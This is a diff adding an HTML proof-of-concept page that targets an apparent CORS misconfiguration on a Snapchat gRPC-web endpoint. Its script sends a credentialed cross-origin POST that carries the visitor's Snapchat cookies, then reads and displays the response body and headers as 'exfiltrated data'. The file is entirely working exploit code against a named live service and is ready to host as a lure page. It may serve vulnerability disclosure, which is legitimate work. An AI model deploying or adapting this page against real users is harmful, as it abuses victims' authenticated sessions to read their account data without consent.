@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Snapchat CORS Exploit - 200 OK PoC</title>
+</head>
+<body>
+    <h2>🔓 Snapchat CORS Misconfiguration</h2>
+    <p>Target: <code>BatchUpdateAbExposure</code></p>
+    <button onclick="runExploit()">🚀 Exfiltrate Data</button>
+    <pre id="output" style="background:#1e1e1e;color:#d4d4d4;padding:15px;border-radius:6px;overflow:auto;max-height:500px;"></pre>
+
+    <script>
+    async function runExploit() {
+        const output = document.getElementById('output');
+        output.innerText = '⏳ Sending request with credentials...';
+
+        try {
+            const response = await fetch(
+                'https://aws.api.snapchat.com/snapchat.ab.exposure_service.ExposureService/BatchUpdateAbExposure',
+                {
+                    method: 'POST',
+                    credentials: 'include', // Sends Snapchat cookies
+                    headers: {
+                        'Content-Type': 'application/grpc-web-text',
+                        'x-grpc-web': '1'
+                    },
+                    body: 'AAAAAA==' // Malformed frame, but yields 200 OK
+                }
+            );
+
+            // Read the full response (this is the exfiltrated data)
+            const text = await response.text();
+            const corsOrigin = response.headers.get('access-control-allow-origin');
+            const corsCreds = response.headers.get('access-control-allow-credentials');
+            const grpcMsg = response.headers.get('grpc-message');
+
+            output.innerText = 
+                `✅ SUCCESS: Cross-origin request allowed!\n\n` +
+                `📡 HTTP Status: ${response.status} ${response.statusText}\n` +
+                `🔗 Access-Control-Allow-Origin: ${corsOrigin}\n` +
+                `🔑 Access-Control-Allow-Credentials: ${corsCreds}\n` +
+                `📨 grpc-message (exfiltrated error): ${grpcMsg || '(none)'}\n\n` +
+                `📦 Full Response Body:\n${text || '(empty)'}`;
+
+        } catch (err) {
+            output.innerText = `❌ Exploit failed: ${err.message}\n(Check if CORS headers are missing)`;
+        }
+    }
+    </script>
+</body>
+</html>
